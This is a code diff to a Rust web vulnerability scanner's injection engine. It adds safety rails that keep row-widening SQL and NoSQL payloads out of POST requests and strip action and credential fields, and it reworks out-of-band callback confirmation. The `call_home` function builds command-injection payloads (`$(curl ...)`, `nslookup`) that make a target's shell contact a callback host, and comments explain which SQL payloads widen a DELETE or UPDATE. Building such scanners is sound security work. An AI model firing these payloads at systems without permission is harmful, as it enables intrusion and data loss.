@@ -14,10 +14,13 @@
 //! parsing / OpenAPI ingestion / JS analysis) and passed in per endpoint.
 
 use crate::engine::{AuthSpec, OastSpec};
+use crate::listen::Listening;
+use crate::oast::Callback;
 use crate::probe::{
     self, Resp, is_server_error, json_typed, pct_decode, pct_encode, send, send_with, typed_default,
 };
 use cfx_finding::Finding;
+use cfx_surface::action;
 use serde::Deserialize;
 use serde_json::{Value, json};
 use std::sync::Arc;
@@ -59,7 +62,7 @@ pub struct InjectParams {
     /// (DELETE, PUT, PATCH). Off by default, which is the same rail the
     /// authorization engine states: read-only is the safe default.
     ///
-    /// This engine already refuses a URL whose query names an action, and the
+    /// This engine already refuses a URL that names an action, and the
     /// comment beside that refusal says testing a button "can also log the scan
     /// out, harden the target, or delete a customer's data; the second outcome is
     /// not worth the first". That reasoning applies word for word to a `DELETE`
@@ -71,7 +74,10 @@ pub struct InjectParams {
     /// POST is deliberately NOT gated. It is the main injection surface (forms,
     /// search, login) and what it usually creates is recoverable, where an
     /// overwrite and a delete are not. Narrowing it to nothing would trade most
-    /// of this engine's value for safety it does not need.
+    /// of this engine's value for safety it does not need. What a POST is not sent
+    /// is a payload that can make a DELETE or UPDATE behind it reach more rows than
+    /// the request names: see `reaches_more_rows` and `Site::holds_a_list`. The NoSQL check
+    /// is left out of it whole, since the operator it sends matches every record.
     #[serde(default)]
     pub test_writes: bool,
     /// Which classes to run (sqli/xss/cmdi/lfi); empty/null = all.
@@ -158,7 +164,8 @@ pub struct InjEndpoint {
     #[serde(default = "d_get")]
     pub method: String,
     pub url: String,
-    /// Query param names to fuzz. Empty = every query param present in `url`.
+    /// Query param names to fuzz, decoded or as they stand in `url`. Empty = every query param
+    /// present in `url`.
     #[serde(default)]
     pub params: Vec<String>,
     /// Body fields to fuzz (their baseline values keep the request well-formed).
@@ -177,6 +184,25 @@ pub struct InjEndpoint {
     #[serde(default)]
     pub path_params: Vec<Value>,
 }
+
+impl InjEndpoint {
+    /// The method of a request that carries the endpoint's body, if it has one. A GET with a
+    /// body, which is also what one given with a body and no method is, goes out as a POST.
+    fn method_with_body(&self) -> String {
+        match self.method.to_uppercase().as_str() {
+            "GET" if !self.body.is_empty() => "POST".to_string(),
+            method => method.to_string(),
+        }
+    }
+}
+
+/// How what was held back is tested after all, for the end of the log line that says it was
+/// not. It names the ways there are, since whoever reads the line may have started the scan
+/// where writes cannot be enabled, and tells nobody to re-run it with an option it lacks. The
+/// tool comes first: a request sent past `crossfyre mcp` is held to no scope file.
+pub(crate) const WITH_WRITES: &str = "Testing it takes test_writes: set it on the same \
+     crossfyre mcp tool, or send \"test_writes\": true with `plessor exec`, to a target you \
+     may change.";
 
 /// How many endpoints get a race burst in one scan. Small on purpose: see
 /// `race`, where every probe is a state change that cannot be undone.
@@ -199,10 +225,10 @@ const SLEEP_THRESHOLD_MS: u128 = 3800;
 /// Three seconds is far longer than a callback needs and far shorter than a
 /// worker can be spared. A target that cannot reach us in three seconds was
 /// never going to confirm this finding anyway.
-pub const OOB_CURL: &str = "curl -s --connect-timeout 2 --max-time 3";
+const OOB_CURL: &str = "curl -s --connect-timeout 2 --max-time 3";
 /// BIND's nslookup accepts `-timeout=`; busybox ignores unknown options rather
 /// than failing, so this is safe on both.
-pub const OOB_NSLOOKUP: &str = "nslookup -timeout=2";
+const OOB_NSLOOKUP: &str = "nslookup -timeout=2";
 
 pub const CMDI_ECHO_A: u64 = 199_933;
 pub const CMDI_ECHO_B: u64 = 314_573;
@@ -238,12 +264,107 @@ const DEFAULT_TASKS: usize = 6;
 /// Nothing about out-of-band detection needs that wait. The callback only has
 /// to arrive before the scan reports. So the payloads go out carrying a marker
 /// that identifies the point that sent them, the finding is built and parked
-/// here, and one poll at the end of the pass decides which of them fired.
+/// here. The callbacks are read while the pass runs, and at its end the ones that came
+/// say which of the parked findings are real.
 pub struct PendingOob {
     /// The per-payload label inside the callback hostname.
     pub marker: String,
-    /// Emitted verbatim if that marker calls back.
+    /// Emitted verbatim if the callback this waits for comes.
     pub finding: Value,
+    pub needs: Needs,
+}
+
+/// Which callback under a payload's marker proves its finding.
+///
+/// A mail scanner, a link preview or a security gateway looks up and fetches the hosts it
+/// sees in text, so a callback alone does not say who made it.
+pub enum Needs {
+    /// Any.
+    Callback,
+    /// One to a host with a label only a shell could have written. See [`call_home`].
+    Shell,
+    /// A request. A name that was looked up and never requested is a finding of its own.
+    Request { looked_up: Value },
+}
+
+impl PendingOob {
+    /// The finding `callbacks` prove, if they prove one.
+    pub fn proven<'a>(&'a self, callbacks: &HashSet<Callback>) -> Option<&'a Value> {
+        if self.answered(callbacks) {
+            return Some(&self.finding);
+        }
+        match &self.needs {
+            Needs::Request { looked_up } if self.called(callbacks) => Some(looked_up),
+            _ => None,
+        }
+    }
+
+    pub fn called(&self, callbacks: &HashSet<Callback>) -> bool {
+        callbacks.iter().any(|c| c.host.contains(&self.marker))
+    }
+
+    pub fn answered(&self, callbacks: &HashSet<Callback>) -> bool {
+        callbacks
+            .iter()
+            .filter(|c| c.host.contains(&self.marker))
+            .any(|c| match self.needs {
+                Needs::Callback => true,
+                Needs::Shell => c
+                    .host
+                    .split('.')
+                    .any(|label| label == CMD_OS || label.parse() == Ok(CMDI_ECHO_A * CMDI_ECHO_B)),
+                Needs::Request { .. } => c.requested,
+            })
+    }
+}
+
+/// Send each finding `callbacks` prove, one for each bug, and return how many were sent.
+///
+/// Two payloads of one bug can come to different proofs, the same path sent once to check an
+/// address and once to fetch it. The stronger one is reported, whichever was sent first.
+fn report_proven(
+    mut pending: Vec<PendingOob>,
+    callbacks: &HashSet<Callback>,
+    found_seen: &SeenSet,
+    tx: &mpsc::UnboundedSender<Value>,
+) -> i64 {
+    pending.sort_by_key(|p| !p.answered(callbacks));
+    let mut found = 0;
+    for p in &pending {
+        if let Some(proven) = p.proven(callbacks)
+            && seen_once(found_seen, finding_identity(proven))
+        {
+            let _ = tx.send(json!({"type":"finding","data": proven}));
+            found += 1;
+        }
+    }
+    found
+}
+
+/// What `%OS%` is in every Windows command prompt, as the callback server writes it.
+const CMD_OS: &str = "windows_nt";
+
+/// The payloads that make a shell call `host` home, started by `sep`.
+///
+/// Each host gets one more label in front, which a shell has to work out: the product of
+/// two numbers, or on Windows a variable. A component that only finds the address in the
+/// text has the label as it was sent, or drops it.
+pub fn call_home(sep: &str, host: &str) -> Vec<String> {
+    let close = match sep {
+        "$(" => ")",
+        "`" => "`",
+        _ => "",
+    };
+    let product = format!("$(({CMDI_ECHO_A}*{CMDI_ECHO_B}))");
+    let mut commands = vec![
+        format!("{sep}{OOB_CURL} http://{product}.{host}/c{close}"),
+        format!("{sep}{OOB_NSLOOKUP} {product}.{host}{close}"),
+    ];
+    // The two separators a Windows command prompt knows.
+    if matches!(sep, "|" | "&&") {
+        commands.push(format!("{sep}{OOB_NSLOOKUP} %OS%.{host}"));
+    }
+    commands
 }
 
 pub type OobQueue = std::sync::Mutex<Vec<PendingOob>>;
@@ -406,6 +527,34 @@ impl Site {
             obj.insert(k.clone(), v.clone());
         }
         Some((Value::Object(obj).to_string(), "application/json"))
+    }
+
+    /// Does the parameter look like a list of ids, by its name (`ids`, `id[]`), its value
+    /// (`5,6`) or its declared type?
+    ///
+    /// Such a value goes into an `IN (<value>)`, where `5 AND 1=1` is the number 1 and
+    /// names row 1, and where MySQL takes the 0 of `'ab' AND '1'='2'` for every name that
+    /// does not begin with a digit.
+    fn holds_a_list(&self) -> bool {
+        let name = self.param.to_ascii_lowercase();
+        let indexed = name
+            .strip_suffix(']')
+            .and_then(|n| n.rsplit_once('['))
+            .is_some_and(|(_, index)| index.bytes().all(|b| b.is_ascii_digit()));
+        let is_id = |item: &str| {
+            let item = item.trim();
+            !item.is_empty()
+                && item
+                    .bytes()
+                    .all(|b| b.is_ascii_alphanumeric() || b == b'-' || b == b'_')
+        };
+        indexed
+            || name.ends_with("ids")
+            || (self.base_value.contains(',') && self.base_value.split(',').all(is_id))
+            || self
+                .body
+                .iter()
+                .any(|(k, _, ty)| *k == self.param && ty.as_deref() == Some("array"))
     }
 
     /// Request headers this site overrides for its payload. Empty for URL/body sites; for a Header
@@ -623,31 +772,24 @@ pub async fn run(mut params: InjectParams, tx: mpsc::UnboundedSender<Value>) {
     // waiting on it. Registering per injection point, then blocking on four
     // polls each, is what made a 45-endpoint scan take an hour while the target
     // sat idle at 0.09% CPU.
-    // Registration is now a single point of failure for the whole pass, where
-    // before every probe registered its own and a transient failure cost only
-    // that probe. So retry it, and if it still fails, SAY SO. A scanner that
-    // quietly stops testing a whole class is the worst failure mode there is:
-    // the report looks the same as a clean one.
-    let mut oob_reg: Option<Arc<crate::oast::OastReg>> = None;
-    if let (Some(oc), Some(http)) = (oast.as_ref(), oast_http.as_ref()) {
-        for attempt in 0..3 {
-            if let Some(r) = oc.register(http).await {
-                oob_reg = Some(Arc::new(r));
-                break;
+    // A registration that fails is a whole class untested, so SAY SO: the report looks the
+    // same as a clean one.
+    let oast = oast.map(Arc::new);
+    let listening = match (&oast, &oast_http) {
+        (Some(oc), Some(http)) => {
+            let listening = Listening::start(oc, http).await;
+            if listening.is_none() {
+                let _ = tx.send(json!({
+                    "type": "log",
+                    "message": "out-of-band callbacks are UNAVAILABLE (registration failed after 3 \
+                                attempts). Blind command injection, blind SSRF and blind XXE cannot be \
+                                confirmed in this run; their absence from the results is not evidence."
+                }));
             }
-            if attempt < 2 {
-                tokio::time::sleep(Duration::from_millis(500 << attempt)).await;
-            }
+            listening
         }
-        if oob_reg.is_none() {
-            let _ = tx.send(json!({
-                "type": "log",
-                "message": "out-of-band callbacks are UNAVAILABLE (registration failed after 3 \
-                            attempts). Blind command injection, blind SSRF and blind XXE cannot be \
-                            confirmed in this run; their absence from the results is not evidence."
-            }));
-        }
-    }
+        _ => None,
+    };
     let oob_queue: Arc<OobQueue> = Arc::new(OobQueue::default());
     crate::probe::meter::reset();
     let xml_seen: Arc<SeenSet> = Arc::new(SeenSet::default());
@@ -658,7 +800,6 @@ pub async fn run(mut params: InjectParams, tx: mpsc::UnboundedSender<Value>) {
             .map(|c| c.to_lowercase())
             .collect::<Vec<String>>(),
     );
-    let oast = oast.map(Arc::new);
     // Race conditions run only when named. Building the recipe here rather than
     // per endpoint keeps the identity fixed for the whole scan, which is what
     // makes the burst a race between one user's requests instead of eight
@@ -764,6 +905,43 @@ pub async fn run(mut params: InjectParams, tx: mpsc::UnboundedSender<Value>) {
             )
         }));
     }
+    let narrowed = |ep: &InjEndpoint| {
+        reads_only(&ep.method) && !may_reach_more_rows(&ep.method_with_body(), params.test_writes)
+    };
+    // Said once a pass, since it is true of every POST in the list.
+    if (classes.is_empty() || classes.iter().any(|c| c == "sqli" || c == "cmdi"))
+        && params.endpoints.iter().any(narrowed)
+    {
+        let _ = tx.send(json!({
+            "type": "log",
+            "message": "POST requests are sent without the payloads that can make a DELETE or \
+                        UPDATE reach more rows than the request names: an SQL OR, and anything \
+                        that ends the statement early with a comment or a `;`. Errors, AND \
+                        conditions and most delays are still tried, except on a parameter that \
+                        looks like a list of ids, since inside an SQL IN (...) an AND selects \
+                        another row. One that goes into such a list without looking like it is \
+                        sent them. An injection only the payloads left out show (a query that \
+                        matches nothing for the value sent, a delay on SQL Server) is untested \
+                        there, not absent. `plessor inject --test-writes` sends them, and so \
+                        does test_injection of crossfyre mcp with test_writes, against a target \
+                        you are willing to change."
+        }));
+    }
+    // On its own, and only where the check would have run: it needs a JSON body.
+    if (classes.is_empty() || classes.iter().any(|c| c == "nosql"))
+        && params.endpoints.iter().any(|ep| {
+            narrowed(ep) && ep.body_type.eq_ignore_ascii_case("json") && !ep.body.is_empty()
+        })
+    {
+        let _ = tx.send(json!({
+            "type": "log",
+            "message": format!(
+                "NoSQL injection is not tested in the JSON body of a POST, so it may still be \
+                 there: its operator matches every record, so a delete would reach them all. \
+                 {WITH_WRITES}"
+            )
+        }));
+    }
     let mut tasks = params.tasks.clamp(1, 16);
 
     let mut found = 0i64;
@@ -830,7 +1008,7 @@ pub async fn run(mut params: InjectParams, tx: mpsc::UnboundedSender<Value>) {
                 client: worker_client,
                 client_nr: client_nr.clone(),
                 oast: oast.clone(),
-                oob_reg: oob_reg.clone(),
+                oob_reg: listening.as_ref().map(|l| l.reg.clone()),
                 oob_queue: Arc::clone(&oob_queue),
                 varying: Arc::clone(&varying),
                 classes: Arc::clone(&classes),
@@ -941,11 +1119,9 @@ pub async fn run(mut params: InjectParams, tx: mpsc::UnboundedSender<Value>) {
         }
     }
 
-    // Out-of-band callbacks, collected once. Everything that was going to call
-    // back has had the whole pass to do it; this is the grace period for a
-    // target that queues its outbound requests, not a per-payload wait.
-    if let (Some(oc), Some(reg), Some(http)) = (oast.as_ref(), oob_reg.as_ref(), oast_http.as_ref())
-    {
+    // Out-of-band callbacks. Everything that was going to call back has had the whole pass
+    // to do it, so the wait here is once for all of them, not per payload.
+    if let Some(listening) = listening {
         let pending: Vec<PendingOob> = oob_queue
             .lock()
             .map(|mut v| std::mem::take(&mut *v))
@@ -954,30 +1130,13 @@ pub async fn run(mut params: InjectParams, tx: mpsc::UnboundedSender<Value>) {
             let _ = tx.send(json!({
                 "type": "log",
                 "message": format!(
-                    "{} out-of-band payload(s) sent; polling once for callbacks",
+                    "{} out-of-band payload(s) sent; reading the last of their callbacks",
                     pending.len()
                 )
             }));
-            let mut hosts: Vec<String> = Vec::new();
-            for wait in [0u64, 2000, 4000] {
-                if wait > 0 {
-                    tokio::time::sleep(Duration::from_millis(wait)).await;
-                }
-                hosts = oc.poll_hosts(http, reg).await;
-                if !hosts.is_empty() {
-                    break;
-                }
-            }
-            for p in pending {
-                if hosts.iter().any(|h| h.contains(&p.marker))
-                    && seen_once(&found_seen, finding_identity(&p.finding))
-                {
-                    let _ = tx.send(json!({"type":"finding","data": p.finding}));
-                    found += 1;
-                }
-            }
         }
-        oc.deregister(http, reg).await;
+        let heard = listening.collect(&pending, &tx).await;
+        found += report_proven(pending, &heard.callbacks, &found_seen, &tx);
     }
 
     // The escalation pass. A file read that discloses a configuration file also
@@ -1355,7 +1514,8 @@ struct EndpointCtx {
     client_nr: Option<Client>,
     oast: Option<Arc<crate::oast::OastClient>>,
     /// One correlation for the whole pass. Every out-of-band payload rides it,
-    /// tagged with its own marker, and a single poll at the end sorts them out.
+    /// tagged with its own marker, which matches a callback read while the pass runs to
+    /// the finding waiting on it.
     oob_reg: Option<Arc<crate::oast::OastReg>>,
     oob_queue: Arc<OobQueue>,
     varying: Arc<VaryingPaths>,
@@ -1465,8 +1625,8 @@ async fn run_endpoint(mut ep: InjEndpoint, ctx: EndpointCtx) -> EndpointOutcome 
         let _ = tx.send(json!({"type":"log","message": format!(
             "skipped {} {} without sending anything at it: the method itself overwrites or \
              destroys the resource, so the request IS the damage and there is no version of it \
-             that is only a test. Whether it is injectable is untested here, not clean. Re-run \
-             with writes enabled against a target you are willing to change.",
+             that is only a test. Whether it is injectable is untested here, not clean. \
+             {WITH_WRITES}",
             ep.method, ep.url
         )}));
         return EndpointOutcome {
@@ -1474,76 +1634,15 @@ async fn run_endpoint(mut ep: InjEndpoint, ctx: EndpointCtx) -> EndpointOutcome 
             starved: false,
         };
     }
-    // Before anything is sent: is submitting this endpoint an action rather than
-    // a test? If so it is skipped whole, not per-parameter, because the other
-    // parameters ride along in the same request. This and the credential check
-    // below sat after the inventory, rate-limit, CORS, XXE and exposure probes,
-    // which send the endpoint's URL as recorded, so a `?action=delete` link was
-    // requested and DVWA's password-change link went out with its password
-    // fields on it before either guard ran (action_rail.rs holds both).
-    {
-        let mut names: Vec<String> = if ep.params.is_empty() {
-            query_param_names(&ep.url)
-        } else {
-            ep.params.clone()
+    let path_is_tested = |ep: &InjEndpoint| {
+        let sites = sites_for(ep, &varying);
+        sites.iter().any(|site| site.loc == Loc::Path)
+    };
+    if !keep_to_a_test(&mut ep, test_writes, path_is_tested, &tx) {
+        return EndpointOutcome {
+            found: 0,
+            starved: false,
         };
-        names.extend(ep.body.iter().map(|b| b.name.clone()));
-        if let Some(verb) = names_an_action(&ep.url) {
-            let _ = tx.send(json!({"type":"log","message": format!(
-                "skipped {} {} without testing it: `{}` in the query names an action, and requesting \
-                 it performs that action. The crawler reports these and does not follow them; neither \
-                 does this. A finding behind a button is not worth logging the scan out to reach.",
-                ep.method, ep.url, verb
-            )}));
-            return EndpointOutcome {
-                found,
-                starved: false,
-            };
-        }
-        if let Some(which) = changes_a_credential(&names) {
-            // Drop the fields that could set the secret; keep the endpoint.
-            //
-            // The first version of this skipped the whole endpoint, on the
-            // reasoning that every parameter rides in the same request. True,
-            // and too blunt: RailsGoat's account form is `POST /users/1` with
-            // `user[password]`, `user[password_confirmation]` AND `user[id]`,
-            // and `user[id]` is a SQL injection. Refusing the endpoint traded a
-            // real high-severity finding for safety that did not need it.
-            //
-            // A request that does not carry a password field cannot set a
-            // password. So those fields leave - from the declared params, from
-            // the body, and from the URL's own query, which is where DVWA
-            // carries them - and everything else is tested as usual. If nothing
-            // survives, there was nothing here but the credential change.
-            let dropped: Vec<String> = names
-                .iter()
-                .filter(|n| is_credential_field(n))
-                .cloned()
-                .collect();
-            ep.params.retain(|n| !is_credential_field(n));
-            ep.body.retain(|f| !is_credential_field(&f.name));
-            for n in &dropped {
-                ep.url = drop_param(&ep.url, n);
-            }
-            let left = ep.params.len() + ep.body.len();
-            let _ = tx.send(json!({"type":"log","message": format!(
-                "{} {}: `{which}` alongside a confirmation field makes this a credential-change \
-                 form, so {} field(s) that could set the secret were removed from the request \
-                 ({}). A request without them cannot change the credential. {}",
-                ep.method, ep.url, dropped.len(), dropped.join(", "),
-                if left == 0 {
-                    "Nothing else was declared here, so the endpoint is not tested.".to_string()
-                } else {
-                    format!("The remaining {left} field(s) are tested as usual.")
-                }
-            )}));
-            if left == 0 {
-                return EndpointOutcome {
-                    found,
-                    starved: false,
-                };
-            }
-        }
     }
     let mut sites = 0usize;
     let mut starved = 0usize;
@@ -1561,7 +1660,7 @@ async fn run_endpoint(mut ep: InjEndpoint, ctx: EndpointCtx) -> EndpointOutcome 
     }
     if want("ratelimit") {
         if let Some(f) =
-            crate::probe::spent("ratelimit", probe_ratelimit(&client, &ep, &rl_seen)).await
+            crate::probe::spent("ratelimit", probe_ratelimit(&client, &ep, &rl_seen, &tx)).await
         {
             let _ = tx.send(json!({"type":"finding","data":f}));
             found += 1;
@@ -1647,6 +1746,8 @@ async fn run_endpoint(mut ep: InjEndpoint, ctx: EndpointCtx) -> EndpointOutcome 
         }
     }
     for site in sites_for(&ep, &varying) {
+        // Of the site and not of the endpoint, whose body may go out with another method.
+        let more_rows = may_reach_more_rows(&site.method, test_writes);
         // Every oracle on this site compares against the baseline, so losing it
         // loses the site - silently, which is the problem. One timed-out
         // request was enough to drop a whole endpoint, and on a target being
@@ -1770,7 +1871,7 @@ async fn run_endpoint(mut ep: InjEndpoint, ctx: EndpointCtx) -> EndpointOutcome 
         };
         if want("sqli") {
             if let Some(f) =
-                crate::probe::spent("sqli", probe_sqli(&client, &site, &baseline)).await
+                crate::probe::spent("sqli", probe_sqli(&client, &site, &baseline, more_rows)).await
             {
                 emit(f, &mut hits);
             }
@@ -1778,7 +1879,14 @@ async fn run_endpoint(mut ep: InjEndpoint, ctx: EndpointCtx) -> EndpointOutcome 
         if want("cmdi") {
             if let Some(f) = crate::probe::spent(
                 "cmdi",
-                probe_cmdi(&client, &site, oast, oob_reg.as_deref(), Some(&oob_queue)),
+                probe_cmdi(
+                    &client,
+                    &site,
+                    more_rows,
+                    oast,
+                    oob_reg.as_deref(),
+                    Some(&oob_queue),
+                ),
             )
             .await
             {
@@ -1839,7 +1947,8 @@ async fn run_endpoint(mut ep: InjEndpoint, ctx: EndpointCtx) -> EndpointOutcome 
                 emit(f, &mut hits);
             }
         }
-        if want("nosql") {
+        // Its first request matches every record, so there is no narrower form to send.
+        if want("nosql") && more_rows {
             if let Some(f) =
                 crate::probe::spent("nosql", probe_nosql(&client, &site, &baseline)).await
             {
@@ -2005,86 +2114,219 @@ pub(crate) fn destroys_a_resource(method: &str) -> bool {
     !reads_only(method)
 }
 
-/// a noun. Testing a button can find a real bug, and it can also log the scan
-/// out, harden the target, or delete a customer's data; the second outcome is
-/// not worth the first.
-fn names_an_action(url: &str) -> Option<String> {
-    const VERBS: &[&str] = &[
-        "toggle",
-        "enable",
-        "disable",
-        "activate",
-        "deactivate",
-        "delete",
-        "destroy",
-        "remove",
-        "reset",
-        "revoke",
-        "purge",
-        "truncate",
-        "wipe",
-        "shutdown",
-        "restart",
-        "reboot",
-        "install",
-        "uninstall",
-        "impersonate",
-        "approve",
-        "reject",
-        "publish",
-        "unpublish",
-        "ban",
-        "unban",
-        "lock",
-        "unlock",
-        "archive",
-        "logout",
-        "signout",
-        "logoff",
-        "deauth",
-        "drop",
-    ];
-    // Same shape as the crawler's rule, and the same reason for its narrowness: a
-    // key that is a verb says it outright, while a verb in a VALUE only counts
-    // under a key that dispatches actions. `?category=archive` is content and
-    // skipping it costs a real endpoint; `?do=toggle-security` is not.
-    const DISPATCH_KEYS: &[&str] = &[
-        "do", "action", "act", "op", "cmd", "task", "mode", "func", "function", "method", "page",
-        "route", "view", "step", "event",
-    ];
-    let tokens = |s: &str| -> Vec<String> {
-        s.split(|c: char| !c.is_ascii_alphanumeric())
-            .filter(|t| !t.is_empty())
-            .map(|t| t.to_ascii_lowercase())
-            .collect()
-    };
-    let q = url.split('?').nth(1)?;
-    for pair in q.split('&') {
-        let (k, v) = pair.split_once('=').unwrap_or((pair, ""));
-        for t in tokens(k) {
-            if VERBS.contains(&t.as_str()) {
-                return Some(t);
-            }
-        }
-        if DISPATCH_KEYS.contains(&k.to_ascii_lowercase().as_str()) {
-            for t in tokens(v) {
-                if VERBS.contains(&t.as_str()) {
-                    return Some(t);
-                }
-            }
+/// May a request of this method carry a payload that [`reaches_more_rows`], or a NoSQL
+/// operator that matches every record?
+///
+/// On a read the worst it does is return more. On a POST the statement may be a
+/// DELETE or an UPDATE, so it waits for `test_writes`.
+fn may_reach_more_rows(method: &str, test_writes: bool) -> bool {
+    test_writes || (reads_only(method) && !method.eq_ignore_ascii_case("POST"))
+}
+
+/// Can this payload make a SQL statement touch rows it would have left alone?
+///
+/// An OR adds rows to a WHERE. A comment or a `;` cuts off what follows the value:
+/// in `UPDATE t SET age=<value> WHERE id=3` that is the whole WHERE, and in
+/// `DELETE ... WHERE id=<value> AND owner=3` it is the owner check. An AND that
+/// leaves the rest of the statement in place narrows a comparison with the value. Inside
+/// an `IN (<value>)` it does not: see [`Site::holds_a_list`].
+fn reaches_more_rows(payload: &str) -> bool {
+    payload.contains("--")
+        || payload.contains(['#', ';'])
+        || payload
+            .split(|c: char| !c.is_ascii_alphanumeric())
+            .any(|w| w.eq_ignore_ascii_case("or"))
+}
+
+/// Hold `ep` to what is a test of it rather than a use of it, before anything is sent:
+/// false when it must not be sent at all, and otherwise with the fields that would change a
+/// credential or press a button gone from it. Each is said on `tx`.
+///
+/// An action named by the URL or by a recorded value skips the endpoint whole. One named by
+/// a field, the `delete` button of a form that also saves, is not performed by a request
+/// without the field, so only that goes. A page with nothing else is still tested where its
+/// `path_is_tested`, and a form is not: sent without its button it may do something else.
+/// This sat after the inventory, rate-limit, CORS, XXE
+/// and exposure probes of the injection pass, which send the endpoint's URL as recorded, so
+/// a `?action=delete` link was requested and DVWA's password-change link went out with its
+/// password fields on it. Structure fuzzing did not have it at all, and sent a JSON
+/// password change whole (action_rail.rs holds each).
+pub(crate) fn keep_to_a_test(
+    ep: &mut InjEndpoint,
+    test_writes: bool,
+    path_is_tested: impl Fn(&InjEndpoint) -> bool,
+    tx: &mpsc::UnboundedSender<Value>,
+) -> bool {
+    // A capture can hand in a form's name as it was sent, `user%5Bemail%5D`, and it is encoded
+    // again on its way out.
+    if !ep.body_type.eq_ignore_ascii_case("json") {
+        ep.body = decoded_fields(std::mem::take(&mut ep.body));
+    }
+    if is_an_action(&ep.method, &ep.url, &ep.body, test_writes, tx) {
+        return false;
+    }
+    ep.params = decoded_names(&ep.url, &ep.params);
+    // All the request carries: a parameter of the URL goes out with each test of another one,
+    // whether or not it was handed in to be tested itself.
+    let mut names = query_param_names(&ep.url);
+    for name in ep.params.iter().chain(ep.body.iter().map(|b| &b.name)) {
+        if !names.contains(name) {
+            names.push(name.clone());
         }
     }
-    None
+    // Drop the fields that could set the secret; keep the endpoint.
+    //
+    // The first version of this skipped the whole endpoint, on the reasoning that every
+    // parameter rides in the same request. True, and too blunt: RailsGoat's account form is
+    // `POST /users/1` with `user[password]`, `user[password_confirmation]` AND `user[id]`,
+    // and `user[id]` is a SQL injection. Refusing the endpoint traded a real high-severity
+    // finding for safety that did not need it.
+    //
+    // A request that does not carry a password field cannot set a password. So those fields
+    // leave - from the declared params, from the body, and from the URL's own query, which
+    // is where DVWA carries them - and everything else is tested as usual. If nothing
+    // survives, there was nothing here but the credential change.
+    let buttons = action_fields(&names);
+    let secrets = credential_change(&names);
+    if buttons.is_empty() && secrets.is_empty() {
+        return true;
+    }
+    for n in buttons.iter().chain(&secrets) {
+        ep.params.retain(|p| p != n);
+        ep.body.retain(|f| f.name != *n);
+        ep.url = drop_param(&ep.url, n);
+    }
+    let in_the_query = if ep.params.is_empty() {
+        query_param_names(&ep.url).len()
+    } else {
+        ep.params.len()
+    };
+    let left = in_the_query + ep.body.len();
+    let reads = !ep.method.eq_ignore_ascii_case("POST") && reads_only(&ep.method);
+    let by_its_path = left == 0 && secrets.is_empty() && reads && path_is_tested(ep);
+    let rest = if by_its_path {
+        "Nothing else was declared here, so only its path is tested.".to_string()
+    } else if left == 0 {
+        "Nothing else was declared here, so the endpoint is not tested, nor is its path."
+            .to_string()
+    } else {
+        format!("The remaining {left} field(s) are tested as usual.")
+    };
+    if !buttons.is_empty() {
+        let _ = tx.send(json!({"type":"log","message": format!(
+            "{} {}: {} field(s) named after an action were removed from the request ({}), \
+             because handing one over is pressing its button. {rest}",
+            ep.method, ep.url, buttons.len(), buttons.join(", "),
+        )}));
+    }
+    if !secrets.is_empty() {
+        let _ = tx.send(json!({"type":"log","message": format!(
+            "{} {}: this is a credential-change form, so {} field(s) that could set the secret \
+             were removed from the request ({}). A request without them cannot change the \
+             credential. {rest}",
+            ep.method, ep.url, secrets.len(), secrets.join(", "),
+        )}));
+    }
+    left > 0 || by_its_path
+}
+
+/// Of `names`, the fields of one request, those that perform an action by being in it.
+pub(crate) fn action_fields(names: &[String]) -> Vec<String> {
+    names
+        .iter()
+        .filter(|n| action::in_name(n).is_some())
+        .cloned()
+        .collect()
+}
+
+/// Whether a request to `url` with the `body` as recorded performs an action, which is said
+/// on `tx` when it does.
+///
+/// Testing a button can find a real bug, and it can also log the scan out, harden the
+/// target, or delete a customer's data; the second outcome is not worth the first. A
+/// `_method` that asks for DELETE is the method and not a button, so `test_writes` allows
+/// it as it allows a DELETE.
+pub(crate) fn is_an_action(
+    method: &str,
+    url: &str,
+    body: &[BodyField],
+    test_writes: bool,
+    tx: &mpsc::UnboundedSender<Value>,
+) -> bool {
+    let named = action::in_url(url).map(|verb| (verb, "URL")).or_else(|| {
+        body.iter()
+            .find_map(|f| action::in_field(&f.name, &f.value))
+            .map(|verb| (verb, "body"))
+    });
+    if let Some((verb, place)) = named {
+        let _ = tx.send(json!({"type":"log","message": format!(
+            "skipped {method} {url} without testing it: `{verb}` in its {place} names an action, \
+             and requesting it performs that action. The crawler reports these and does not \
+             follow them; neither does this. A finding behind a button is not worth logging the \
+             scan out to reach."
+        )}));
+        return true;
+    }
+    let asks_for_delete = |name: &str, value: &str| {
+        name.eq_ignore_ascii_case("_method") && value.trim().eq_ignore_ascii_case("delete")
+    };
+    let overridden = body.iter().any(|f| asks_for_delete(&f.name, &f.value))
+        || query_param_names(url)
+            .iter()
+            .any(|n| current_value(url, n).is_some_and(|v| asks_for_delete(n, &v)));
+    if overridden && !test_writes {
+        let _ = tx.send(json!({"type":"log","message": format!(
+            "skipped {method} {url} without sending anything at it: its `_method` field asks for \
+             DELETE, so the request IS the damage. Untested here, not clean. {WITH_WRITES}"
+        )}));
+        return true;
+    }
+    false
+}
+
+/// Of `names`, the fields of one request, those to leave out of it: every one that could set
+/// a credential when together they are a form that changes one, and none otherwise.
+pub(crate) fn credential_change(names: &[String]) -> Vec<String> {
+    if !changes_a_credential(names) {
+        return Vec::new();
+    }
+    names
+        .iter()
+        .filter(|n| is_credential_field(n))
+        .cloned()
+        .collect()
 }
 
 /// A field that could SET a credential if it rides in the request.
-fn is_credential_field(name: &str) -> bool {
+pub(crate) fn is_credential_field(name: &str) -> bool {
     let n = name.to_ascii_lowercase();
-    n.contains("password") || n.contains("passwd") || n.contains("pwd") || n.contains("secret")
+    if SECRETS.iter().any(|w| n.contains(w)) {
+        return true;
+    }
+    // These two are inside ordinary names as well (`passenger`, `pwa`), so they count only
+    // where a word ends, with or without a number: `pass1`, `user_pass`, `newPass`, `pw2`.
+    action::words(name).iter().any(|w| {
+        let w = copied(w);
+        w == "pw" || (w.ends_with("pass") && !matches!(w, "bypass" | "compass"))
+    })
+}
+
+/// What a credential is called wherever it stands in a field's name.
+const SECRETS: &[&str] = &["password", "passwd", "passphrase", "pwd", "secret"];
+
+/// The word that `word` is a second copy of, or `word`: forms number their two passwords
+/// (`pass2`) or put a letter or two before one of them (`repwd`, `cpassword`).
+fn copied(word: &str) -> &str {
+    let word = word.trim_end_matches(|c: char| c.is_ascii_digit());
+    ["re", "c", "r"]
+        .iter()
+        .filter_map(|mark| word.strip_prefix(mark))
+        .find(|w| SECRETS.contains(w) || matches!(*w, "pass" | "pw"))
+        .unwrap_or(word)
 }
 
 /// Remove one parameter from a URL's query entirely.
